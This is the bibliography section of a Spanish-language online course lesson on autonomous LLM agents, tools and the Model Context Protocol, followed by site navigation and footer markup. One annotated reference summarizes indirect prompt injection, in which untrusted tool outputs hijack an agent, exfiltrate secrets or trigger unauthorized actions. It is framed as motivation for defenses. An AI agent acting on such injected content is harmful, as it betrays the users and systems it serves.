+<span class="course-tier-badge tier-research">INVESTIGACIÓN PRO · LITERATURA PRIMARIA Y BIBLIOGRAFÍA</span>
+<h2 id="6-literatura-primaria-y-bibliografia-profunda">6. Literatura Primaria y Bibliografía Profunda</h2>
+<div class="ia-bib-group">
+<h3 id="obras-fundacionales-y-articulos-seminales">Obras Fundacionales y Artículos Seminales</h3>
+<ol class="ia-references-list">
+<li><strong>Fikes, R. E., &amp; Nilsson, N. J.</strong> (1971). STRIPS: A New Approach to the Application of Theorem Proving to Problem Solving. <em>Artificial Intelligence</em>, 2(3–4), 189–208. — Estableció esquemas de acciones basados en precondiciones y efectos para planificación simbólica automatizada, introduciendo las abstracciones de transición de estado que aún inspiran los contratos tipados de herramientas. Estudia la Sección 2 sobre precondiciones y listas de adición/borrado como precursoras de la verificación determinista.</li>
+<li><strong>Kaelbling, L. P., Littman, M. L., &amp; Cassandra, A. R.</strong> (1998). Planning and Acting in Partially Observable Stochastic Domains. <em>Artificial Intelligence</em>, 101(1–2), 99–134. — Ofreció la formalización canónica de los Procesos de Decisión de Markov Parcialmente Observables (POMDP) y las actualizaciones de estados de creencia bajo información incompleta. Estudia la Sección 2 para modelar el historial de interacción de un LLM como estado de creencia aproximado actualizado por observaciones de herramientas.</li>
+<li><strong>Yao, S., Zhao, J., Yu, D., Du, N., Shafran, I., Narasimhan, K., &amp; Cao, Y.</strong> (2023). ReAct: Synergizing Reasoning and Acting in Language Models. <em>International Conference on Learning Representations (ICLR)</em>. <a href="https://arxiv.org/abs/2210.03629" target="_blank" rel="noopener noreferrer">arXiv:2210.03629</a>. — Intercaló trazas explícitas de razonamiento en cadena con acciones externas de herramientas y observaciones fundamentadas del entorno, reduciendo drásticamente alucinaciones y propagación de errores frente al razonamiento en lazo abierto. Estudia la Sección 2 sobre el ciclo pensamiento-acción-observación que se volvió la arquitectura canónica de agentes LLM.</li>
+<li><strong>Schick, T., Dwivedi-Yu, J., Dessì, R., Raileanu, R., Lomeli, M., Hambro, E., Zettlemoyer, L., Cancedda, N., &amp; Scialom, T.</strong> (2023). Toolformer: Language Models Can Teach Themselves to Use Tools. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 36, 68539–68551. — Demostró aprendizaje autosupervisado de herramientas filtrando llamadas candidatas a APIs mediante un criterio de reducción de pérdida que conserva solo invocaciones que disminuyen realmente la perplejidad. Estudia la Sección 2 sobre trayectorias autogeneradas con calculadoras, buscadores y calendarios.</li>
+<li><strong>Shinn, N., Cassano, F., Gopinath, A., Narasimhan, K., &amp; Yao, S.</strong> (2023). Reflexion: Language Agents with Verbal Reinforcement Learning. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 36, 8634–8652. — Elevó la tasa de éxito de los agentes entre intentos secuenciales almacenando autocríticas verbales concisas en memoria episódica sin actualizar pesos del modelo. Estudia la Sección 3 sobre el acoplamiento de evaluadores deterministas (pruebas unitarias, compiladores) con reflexión episódica contra el error compuesto.</li>
+</ol>
+</div>
+<div class="ia-bib-group">
+<h3 id="arquitecturas-modernas-escalamiento-y-sistemas">Arquitecturas Modernas, Escalamiento y Sistemas</h3>
+<ol class="ia-references-list">
+<li><strong>Willard, B. T., &amp; Louf, R.</strong> (2023). Efficient Guided Generation for Large Language Models. <em>Preprint</em>. — Introdujo la indexación de autómatas finitos sobre vocabularios de tokens para imponer restricciones de expresiones regulares y JSON Schema durante la decodificación autorregresiva con sobrecarga despreciable por token. Estudia la Sección 3 sobre máscaras de logits precomputadas para garantizar llamadas a herramientas 100% válidas sintácticamente.</li>
+<li><strong>Jimenez, C. E., Yang, J., Wettig, A., Yao, S., Pei, K., Press, O., &amp; Narasimhan, K.</strong> (2024). SWE-bench: Can Language Models Resolve Real-World GitHub Issues? <em>International Conference on Learning Representations (ICLR)</em>. — Sustituyó acertijos sintéticos de código por 2.294 incidencias reales de GitHub verificadas por baterías ejecutables de pruebas, consolidándose como el benchmark de referencia para agentes autónomos de ingeniería de software. Estudia la taxonomía de fallos de la Sección 5 que muestra cómo la navegación multiarchivo y las pruebas distinguen a los mejores agentes.</li>
+<li><strong>Yang, J., Jimenez, C. E., Wettig, A., Lieret, K., Yao, S., Narasimhan, K., &amp; Press, O.</strong> (2024). SWE-agent: Agent-Computer Interfaces Enable Automated Software Engineering. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 37. — Demostró que Interfaces Agente-Computadora (ACIs) diseñadas a medida —con visores paginados de archivos, ediciones con verificación sintáctica y retroalimentación concisa— superan ampliamente el acceso crudo a consola. Estudia la Sección 3 sobre la ergonomía de interfaz como multiplicador de sistemas de primer orden.</li>
+<li><strong>Greshake, K., Abdelnabi, S., Mishra, S., Endres, C., Holz, T., &amp; Fritz, M.</strong> (2023). Not What You've Signed Up For: Compromising Real-World LLM-Integrated Applications with Indirect Prompt Injection. <em>Proceedings of the 16th ACM Workshop on Artificial Intelligence and Security (AISec)</em>, 79–90. — Formalizó ataques de inyección indirecta de prompts en los que salidas externas no confiables secuestran el flujo de control del agente, exfiltran secretos o disparan efectos secundarios no autorizados. Estudia la taxonomía de amenazas que motiva la separación de privilegios, la aprobación humana y el aislamiento en <em>sandbox</em>.</li>
+<li><strong>Wang, G., Xie, Y., Jiang, Y., Mandlekar, A., Xiao, C., Zhu, Y., Fan, L., &amp; Anandkumar, A.</strong> (2024). Voyager: An Open-Ended Embodied Agent with Large Language Models. <em>Transactions on Machine Learning Research (TMLR)</em>. — Mostró cómo un agente autónomo puede acumular una biblioteca composicional y verificada de habilidades ejecutables en código guiada por un currículo automático y retroalimentación iterativa de ejecución. Estudia la Sección 2 sobre reutilización de habilidades ejecutables como memoria procedimental persistente.</li>
+</ol>
+</div>
+<div class="ia-bib-group">
+<h3 id="libros-de-texto-revisiones-y-especificaciones">Libros de Texto, Revisiones y Especificaciones</h3>
+<ol class="ia-references-list">
+<li><strong>Russell, S., &amp; Norvig, P.</strong> (2020). <em>Artificial Intelligence: A Modern Approach</em> (4.ª ed.). Pearson. — Brinda la síntesis de referencia sobre agentes racionales, búsqueda, planificación clásica, incertidumbre y toma de decisiones secuencial bajo observabilidad parcial. Estudia los Capítulos 2, 11 y 17 para anclar los agentes LLM modernos en la teoría clásica de la decisión.</li>
+<li><strong>Anthropic &amp; Model Context Protocol Maintainers.</strong> (2024–2025). <em>Model Context Protocol (MCP) Specification</em>. Estándar de Protocolo Abierto. <a href="https://modelcontextprotocol.io/specification" target="_blank" rel="noopener noreferrer">https://modelcontextprotocol.io/specification</a>. — Define la arquitectura abierta anfitrión-cliente-servidor, el ciclo de negociación de capacidades, las primitivas tipadas <code class="ia-inline-code">tools/list</code> y <code class="ia-inline-code">tools/call</code>, <code class="ia-inline-code">resources</code>, <code class="ia-inline-code">prompts</code> y los transportes stdio y Streamable HTTP sobre JSON-RPC 2.0. Estudia las directrices de seguridad y consentimiento del usuario junto con el apretón de manos de inicialización.</li>
+<li><strong>JSON-RPC Working Group.</strong> (2013). <em>JSON-RPC 2.0 Specification</em> y <strong>JSON Schema Specification</strong> (Draft 2020-12). <a href="https://www.jsonrpc.org/specification" target="_blank" rel="noopener noreferrer">https://www.jsonrpc.org/specification</a> · <a href="https://json-schema.org/specification" target="_blank" rel="noopener noreferrer">https://json-schema.org/specification</a>. — Especifican el entramado ligero de llamadas a procedimientos remotos sin estado y la gramática declarativa de validación de tipos que sustentan los contratos MCP y la decodificación estructurada restringida por gramática. Estudia los identificadores de correlación solicitud-respuesta, objetos de error estructurados y reglas estrictas <code class="ia-inline-code">additionalProperties: false</code>.</li>
+</ol>
+</div>
+</section>
+              </div>
+
+              <div id="course-unlock-research-banner" hidden>
+                <div style="flex:1 1 280px;min-width:0;">
+                  <span class="course-tier-badge tier-research">¿LISTO PARA PROFUNDIZAR?</span>
+                  <h3 style="margin:0 0 0.35rem;font-size:1.2rem;">Desbloquea Matemática Formal, Código y Bibliografía Anotada</h3>
+                  <p style="margin:0;color:var(--text-secondary);font-size:0.9rem;line-height:1.55;">Ya completaste la base sin matemáticas. Cambia al Modo Completo para explorar ecuaciones, código, ejercicios de seminario y literatura primaria.</p>
+                </div>
+                <button type="button" id="btn-unlock-research" class="btn-editorial primary"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><path d="M13 2.5L4.8 13.2h6L10.8 21.5 19.2 10.8h-6L13 2.5Z"/></svg> Ver Lección Completa</button>
+              </div>
+
+              <div class="course-complete-bar">
+                <div class="course-complete-left">
+                  <button type="button" id="btn-mark-lesson-complete" data-canonical-id="agentes-autonomos" aria-pressed="false"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M8.3 12.4l2.5 2.5 5-5"/></svg> Marcar como Completada</button>
+                  <span id="lesson-progress-mini">0 / 30</span>
+                </div>
+                <div class="course-complete-right">
+                  <a href="/cursos/modelos-difusion.html" class="btn-editorial primary">Siguiente: Lección 19 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 12h14.7"/><path d="M13.5 6.2l5.7 5.8-5.7 5.8"/></svg></a>
+                </div>
+              </div>
+
+              <section id="ia-cite-box" class="ia-cite-box" aria-label="Citar esta lección">
+                <div class="ia-cite-header">
+                  <h3><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M14 2.5H6.5a2 2 0 0 0-2 2v15a2 2 0 0 0 2 2h11a2 2 0 0 0 2-2V8l-5.5-5.5Z"/><path d="M14 2.5V8h5.5"/><path d="M8.5 13h7"/><path d="M8.5 17h5"/></svg> Citar esta Lección</h3>
+                  <div class="ia-cite-tabs" role="tablist">
+                    <button type="button" class="ia-cite-tab active" data-cite-tab="bibtex" role="tab" aria-selected="true">BibTeX</button>
+                    <button type="button" class="ia-cite-tab" data-cite-tab="apa" role="tab" aria-selected="false">APA</button>
+                  </div>
+                </div>
+                <pre class="ia-cite-pre active" data-cite-panel="bibtex"><code>@misc{ruichislab2026_agentes_autonomos,
+  author       = {{Ruichis Lab}},
+  title        = {{Agentes Autónomos, Herramientas y MCP}},
+  year         = {2026},
+  howpublished = {Cursos Gratis de IA: De Cero a Investigación — Ruichis Lab (https://ruichislab.com/cursos/agentes-autonomos.html)},
+  note         = {Lección 18 (RL-306)}
+}</code></pre>
+                <pre class="ia-cite-pre" data-cite-panel="apa" hidden><code>Ruichis Lab. (2026). Agentes Autónomos, Herramientas y MCP [Lección 18, RL-306]. Cursos Gratis de IA: De Cero a Investigación. https://ruichislab.com/cursos/agentes-autonomos.html</code></pre>
+                <div class="ia-cite-actions">
+                  <button type="button" id="btn-copy-citation" class="btn-puzzle-tool"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="1.8"/><path d="M5 15H4.8A1.8 1.8 0 0 1 3 13.2V4.8A1.8 1.8 0 0 1 4.8 3h8.4A1.8 1.8 0 0 1 15 4.8V5"/></svg> Copiar Cita</button>
+                </div>
+              </section>
+
+              <div class="ia-related-section"><h3>Lecciones Relacionadas</h3><div class="ia-related-grid"><a href="/cursos/rag-generacion-aumentada.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M4 5.5v13"/><path d="M8 4v16"/><path d="M12 6.5l3.5 13"/><rect x="15.5" y="4.5" width="4.5" height="15" rx="0.8"/></svg></span>
+          <div><strong>RAG: Conectar la IA a Tus Documentos</strong><span>RL-305 - 14–17 min</span></div>
+        </a>
+                <a href="/cursos/prompt-engineering.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M20.2 4.3a5.2 5.2 0 0 0-7.4 0L5.5 11.6V18.5h6.9l7.8-7.8a4.5 4.5 0 0 0 0-6.4Z"/><path d="M16 8L3.5 20.5"/><path d="M17.5 14.5H9.5"/></svg></span>
+          <div><strong>Cómo Dar Buenas Instrucciones (Prompting)</strong><span>RL-102 - 12–15 min</span></div>
+        </a>
+                <a href="/cursos/ia-en-codigo-desarrollo.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M8.5 8l-4 4 4 4"/><path d="M15.5 8l4 4-4 4"/><path d="M13.3 5.5l-2.6 13"/></svg></span>
+          <div><strong>IA para Programación y Software</strong><span>RL-501 - 14–17 min</span></div>
+        </a></div></div>
+
+              <div class="ia-prev-next-nav">
+                <a href="/cursos/rag-generacion-aumentada.html" class="ia-pn-btn" style="text-decoration:none;color:inherit;"><span><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M19.5 12H4.8"/><path d="M10.5 6.2L4.8 12l5.7 5.8"/></svg> Lección 17</span><strong>RAG: Conectar la IA a Tus Documentos</strong></a>
+                <a href="/cursos/modelos-difusion.html" class="ia-pn-btn next" style="text-decoration:none;color:inherit;"><span>Lección 19 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 12h14.7"/><path d="M13.5 6.2l5.7 5.8-5.7 5.8"/></svg></span><strong>Modelos de Difusión y Creación de Imágenes</strong></a>
+              </div>
+            </article>
+          </div>
+          <section class="retention-next-strip reveal-on-scroll">
+    <span class="editorial-section-num">SIGUE EXPLORANDO</span>
+    <div class="retention-next-grid">
+      <a href="/juegos/sudoku-online-gratis.html" class="retention-next-card">
+        <span class="retention-next-kicker">PAUSA COGNITIVA</span>
+        <h3>Jugar Sudoku 9x9 Gratis</h3>
+        <p>Despeja el residuo atencional tras estudiar con un tablero rápido sin anuncios.</p>
+      </a>
+      <a href="/libros/productividad-asimetrica-es.html" class="retention-next-card">
+        <span class="retention-next-kicker">EDITORIAL RUICHIS LAB</span>
+        <h3>Productividad Asimétrica</h3>
+        <p>Conoce el protocolo de ejecución profunda en bloques de 2 horas en Amazon.</p>
+      </a>
+    </div>
+  </section>
+        </div>
+      </section>
+  </main>
+
+  <footer class="footer-cyber">
+    <div class="container">
+      <div class="footer-content">
+        <div class="footer-section">
+          <h3>RUICHIS LAB</h3>
+          <p>Estudio independiente enfocado en libros de foco profundo, cuadernos de pasatiempos, juegos web sin anuncios y apps Android offline para proteger tu atención.</p>
+          <p style="color:var(--primary-color);font-family:var(--font-mono);font-size:0.78rem;">Disponible en Amazon, Google Play y Microsoft Store</p>
+        </div>
+
+        <div class="footer-section">
+          <h3>EXPLORAR</h3>
+          <p><a href="/libros/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4 5.5v13"/><path d="M8 4v16"/><path d="M12 6.5l3.5 13"/><rect x="15.5" y="4.5" width="4.5" height="15" rx="0.8"/></svg> Catálogo de Libros (5 Títulos)</a></p>
+          <p><a href="/juegos/sudoku-online-gratis.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M9 3v18"/><path d="M15 3v18"/><path d="M3 9h18"/><path d="M3 15h18"/></svg> Sudoku Online Gratis</a></p>
+          <p><a href="/juegos/sopas-de-letras-gratis.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3.5" y="3.5" width="13" height="13" rx="2"/><path d="M8 3.5v13"/><path d="M12 3.5v13"/><path d="M3.5 8h13"/><path d="M3.5 12h13"/><path d="M15.2 15.2L20.5 20.5"/></svg> Sopas de Letras Gratis</a></p>
+          <p><a href="/guias/como-jugar-sudoku.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 19.5A2.5 2.5 0 0 1 7 17h12.5"/><path d="M7 2.5h12.5v19H7a2.5 2.5 0 0 1-2.5-2.5V5A2.5 2.5 0 0 1 7 2.5Z"/></svg> Guía: Cómo Jugar Sudoku</a></p>
+          <p><a href="/guias/juegos-mentales-sin-internet.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M3.5 3.5l17 17"/><path d="M16.7 11.5A8 8 0 0 0 12 10c-.6 0-1.3.1-1.9.2"/><path d="M5 10.5a11.5 11.5 0 0 1 2.2-1.6"/><path d="M2 8.2a15.2 15.2 0 0 1 4.2-2.6"/><path d="M10.5 5a15.2 15.2 0 0 1 11.5 3.2"/><path d="M8.8 14.8a4.7 4.7 0 0 1 5.8-.5"/><path d="M12 18.5h.01"/></svg> Juegos Mentales sin Internet</a></p>
+          <p><a href="/juegos/ruichis-lab-juegos-mentales.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6.5 11.5h11v6.2a2.3 2.3 0 0 1-2.3 2.3H8.8a2.3 2.3 0 0 1-2.3-2.3v-6.2Z"/><path d="M7.5 11.5a4.5 4.5 0 0 1 9 0"/><path d="M9.4 6.6L8 4.5"/><path d="M14.6 6.6L16 4.5"/><path d="M3.8 12.2v4.5"/><path d="M20.2 12.2v4.5"/></svg> App Android: Juegos mentales</a></p>
+          <p><a href="/cursos/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M2.5 9.5L12 4.8l9.5 4.7-9.5 4.7L2.5 9.5Z"/><path d="M6.5 11.7v4.6c0 1.4 2.5 2.7 5.5 2.7s5.5-1.3 5.5-2.7v-4.6"/><path d="M20.5 10.5v5.5"/></svg> Cursos Gratis de IA (30 Lecciones)</a></p>
+          <p><a href="/es/software/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M12 2.8l7.5 3.1v5.8c0 4.6-3.2 8.2-7.5 9.5-4.3-1.3-7.5-4.9-7.5-9.5V5.9L12 2.8Z"/><rect x="9.5" y="11" width="5" height="4" rx="0.8"/><path d="M10.5 11V9.5a1.5 1.5 0 0 1 3 0V11"/></svg> Software y Privacidad</a></p>
+        </div>
+
+        <div class="footer-section">
+          <h3>CONTACTO Y TIENDAS</h3>
+          <p><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3" y="5.5" width="18" height="13" rx="2"/><path d="M3.6 6.5l8.4 6.2 8.4-6.2"/></svg> <a href="mailto:contacto@ruichislab.com" style="color:var(--primary-color);text-decoration:none;">contacto@ruichislab.com</a></p>
+          <p><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M12 21s6.5-5.6 6.5-10.5a6.5 6.5 0 1 0-13 0C5.5 15.4 12 21 12 21Z"/><circle cx="12" cy="10.5" r="2.3"/></svg> Bogotá, D.C., Colombia</p>
+          <div class="social-links" style="margin-top:0.85rem;flex-wrap:wrap;gap:0.5rem;">
+            <a href="https://www.amazon.com/s?k=Ruichis+Lab" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4 17.5c4.6 3.1 10.6 3.1 15.2 0"/><path d="M17.5 16l2.5 1.1-.8 2.6"/><path d="M9.5 11.2c0-1.9 1.4-3.2 3.2-3.2 1.6 0 2.8 1 2.8 2.8V15"/><path d="M15.5 12c-1.8-.1-4.8.2-4.8 2 0 1 .9 1.6 2 1.6 1.5 0 2.8-.9 2.8-2.3"/></svg> Amazon</a>
+            <a href="https://play.google.com/store/apps/details?id=com.ruichislab.juegosmentales" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M5 3.6v16.8a1 1 0 0 0 1.5.86l13.2-8.4a1 1 0 0 0 0-1.72L6.5 2.74A1 1 0 0 0 5 3.6Z"/><path d="M5.4 3.4l9.8 11.9"/><path d="M5.4 20.6l9.8-11.9"/></svg> Google Play</a>
+            <a href="https://github.com/ruichislab/" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M9 19c-4.5 1.4-4.5-2.3-6-2.8"/><path d="M15 21v-3.3a3 3 0 0 0-.8-2.3c2.8-.3 5.8-1.4 5.8-6.2a4.8 4.8 0 0 0-1.3-3.3 4.5 4.5 0 0 0-.1-3.3s-1.1-.3-3.5 1.3a12 12 0 0 0-6.2 0C6.5 2.3 5.4 2.6 5.4 2.6a4.5 4.5 0 0 0-.1 3.3A4.8 4.8 0 0 0 4 9.2c0 4.8 3 5.9 5.8 6.2a3 3 0 0 0-.8 2.3V21"/></svg> GitHub</a>
+          </div>
+        </div>
+      </div>
+
+      <div class="footer-legal-row" aria-label="Enlaces legales y de privacidad">
+        <a href="/legal/politica-de-privacidad.html">Política de Privacidad</a>
+        <a href="/legal/politica-de-cookies.html">Política de Cookies</a>
+        <a href="/legal/terminos-y-condiciones.html">Términos de Uso</a>
+        <a href="/juegosmentales/privacidad.html">Privacidad App Android</a>
+        <a href="/es/feed.xml">RSS</a>
+        <button type="button" class="footer-legal-btn" data-open-cookie-settings><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6 4v10M6 18v2"/><circle cx="6" cy="16" r="2"/><path d="M12 4v4M12 12v8"/><circle cx="12" cy="10" r="2"/><path d="M18 4v12M18 20v0"/><circle cx="18" cy="18" r="2"/></svg> Configurar Cookies</button>
+      </div>
+
+      <div class="footer-bottom">
+        <p>&copy; 2026 Ruichis Lab. Todos los derechos reservados. Bogotá, Colombia.</p>
+      </div>
+    </div>
+  </footer>
+
+  <button type="button" id="btn-back-to-top" class="btn-back-to-top" aria-label="Volver arriba" title="Volver arriba"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><path d="M12 19.5V4.8"/><path d="M6.2 10.5L12 4.8l5.8 5.7"/></svg></button>
+
+  <script defer src="/src/js/icons.js"></script>
+  <script defer src="/src/js/enciclopedia-datos.js"></script>
+  <script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js" crossorigin="anonymous"></script>
+  <script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" crossorigin="anonymous"></script>
+  <script>
+    (function(){
+      var done=false;
+      function renderKatex(){
+        if(done) return;
+        var el=document.getElementById('ia-static-article');
+        if(el && typeof window.renderMathInElement==='function'){
+          done=true;
+          window.renderMathInElement(el,{
+            delimiters:[{left:'$$',right:'$$',display:true},{left:'$',right:'$',display:false}],
+            ignoredTags:['script','noscript','style','textarea','pre','code'],
+            throwOnError:false
+          });
+        }
+      }
+      document.addEventListener('DOMContentLoaded',renderKatex);
+      window.addEventListener('load',renderKatex);
+    })();
+  </script>
+  <script defer src="/src/js/consent-analytics.js"></script>
+  <script defer src="/src/js/retention.js"></script>
+  <script defer src="/src/js/site.js"></script>
+</body>
+</html>
